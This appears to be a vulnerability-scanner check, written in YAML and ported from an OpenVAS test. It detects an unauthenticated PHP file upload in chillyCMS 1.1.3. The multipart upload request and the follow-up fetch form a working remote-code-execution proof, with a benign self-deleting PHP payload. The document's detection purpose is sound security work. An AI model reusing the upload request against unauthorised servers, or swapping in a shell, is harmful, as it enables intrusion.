@@ -1,0 +1,132 @@
+# chillyCMS admin/media.site.php unauthenticated arbitrary file upload (no CVE)
+#
+# chillyCMS 1.1.3 lets anyone post a multipart form to admin/media.site.php and
+# stores the uploaded file under <install>/tmp/ with its original name, so a
+# .php file is then served by the web server and executed.
+#
+# Detection, for each usual folder (/chillyCMS, /cms, web root):
+#   1. GET <dir>/index.php must answer 200 and carry a chillyCMS page marker.
+#   2. POST a multipart form to <dir>/admin/media.site.php uploading a random
+#      .php file whose code prints a random token followed by a product that
+#      only PHP can compute, then removes itself.
+#   3. GET <dir>/tmp/<name>.php must print token + product. The computed value
+#      is absent from the uploaded source, so a reflected copy of the request
+#      never matches. QoD 97.
+# The probe writes (and immediately deletes) one small file: tagged intrusive.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_chillyCMS_43263.nasl (GPL-2.0-only);
+# the NASL only checks the upload answer, this feed runs the file.
+uid: 719e2a5b-0b92-471b-b23f-7b95999e8980
+name: "chillyCMS media.site.php unauthenticated arbitrary file upload"
+description: |
+  Tests chillyCMS for the unauthenticated file upload in admin/media.site.php.
+  Under the usual folders (/chillyCMS, /cms, the web root) the feed first
+  checks that index.php answers 200 with a chillyCMS page marker. It then
+  uploads a small PHP file with a random name to admin/media.site.php and
+  requests it from the tmp folder. The file prints a random token followed by
+  the result of a multiplication, then deletes itself; seeing the token with
+  the computed result in the reply proves the uploaded file was stored and run
+  by the server. The file is removed as soon as it runs.
+cves: []
+severity: high
+category: rce
+confidence_base: 0.30
+tags: [chillycms, cms, php, file-upload, rce, intrusive, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/exploits/34641"
+  - "https://www.securityfocus.com/bid/43263"
+
+steps:
+  - id: marker
+    action: script
+    code: |
+      "noctis" + oob_token.sub_string(0, 8) + oob_token.sub_string(9, 4)
+    store_as: tok
+
+  - id: init-index
+    action: set_var
+    var_name: idx
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/chillyCMS", "/cms", ""]
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {status: 0, body: ""}
+
+  - id: index-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: idx
+
+  - id: gate
+    action: script
+    code: |
+      let ok = false;
+      if idx.status == 200 && type_of(idx.body) == "string" {
+        let b = idx.body;
+        if stridx(b, "\">chillyCMS</a>") >= 0 || stridx(b, "Template by <a href=\"http://arcsin.se/\">Arcsin</a>") >= 0 || stridx(b, "designed by <a href=\"http://FrozenPepper.de\"> FrozenPepper </a>") >= 0 || stridx(b, "Design by <a href=\"http://www.styleshout.com/\">styleshout</a>") >= 0 {
+          ok = true;
+        }
+      }
+      ok
+    store_as: is_chilly
+
+  - id: upload
+    action: http_request
+    method: POST
+    path: "{{dir}}/admin/media.site.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "is_chilly == true"
+    headers:
+      Content-Type: "multipart/form-data; boundary=----x"
+    body: "------x\r\nContent-Disposition: form-data; name=\"name\"\r\n\r\n\r\n------x\r\nContent-Disposition: form-data; name=\"pw\"\r\n\r\n\r\n------x\r\nContent-Disposition: form-data; name=\"sentfile\"\r\n\r\n\r\n------x\r\nContent-Disposition: form-data; name=\"destination\"\r\n\r\n\r\n------x\r\nContent-Disposition: form-data; name=\"action\"\r\n\r\n\r\n------x\r\nContent-Disposition: form-data; name=\"file\"\r\n\r\n\r\n------x\r\nContent-Disposition: form-data; name=\"parent\"\r\n\r\n\r\n------x\r\nContent-Disposition: form-data; name=\"newfolder\"\r\n\r\n\r\n------x\r\nContent-Disposition: form-data; name=\"folder\"\r\n\r\n\r\n------x\r\nContent-Disposition: form-data; name=\"file\"; filename=\"{{tok}}.php\"\r\nContent-Type: application/octet-stream\r\n\r\n<?php echo \"{{tok}}=\" . (1337*7); @unlink(__FILE__); ?>\r\n------x--\r\n"
+    store_as: up
+
+  - id: run-file
+    action: http_request
+    method: GET
+    path: "{{dir}}/tmp/{{tok}}.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "is_chilly == true"
+    store_as: run
+
+  - id: executed-check
+    action: script
+    condition: "is_chilly == true && run.status == 200"
+    code: |
+      let r = "no";
+      if type_of(run.body) == "string" && egrep("(?m)^\\s*" + tok + "=9359\\s*$", run.body) != "" { r = "executed"; }
+      r
+    store_as: verdict
+
+  - id: executed
+    action: match
+    source: verdict
+    pattern: "^executed$"
+    condition: "is_chilly == true && run.status == 200"
+    on_match:
+      finding:
+        title: "chillyCMS media.site.php unauthenticated arbitrary file upload"
+        description: "An unauthenticated multipart request to admin/media.site.php stored a PHP file in the tmp folder, and requesting it made the server run it: the reply held the random token and the computed result 9359. Anyone can run PHP code as the web server user. The test file deleted itself."
+        remediation: "Remove chillyCMS or restrict admin/media.site.php to authenticated administrators, reject executable extensions on upload and serve the tmp folder without script execution."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "{{dir}}/admin/media.site.php accepted an unauthenticated upload and {{dir}}/tmp/{{tok}}.php returned {{tok}}=9359"
+      stop: true
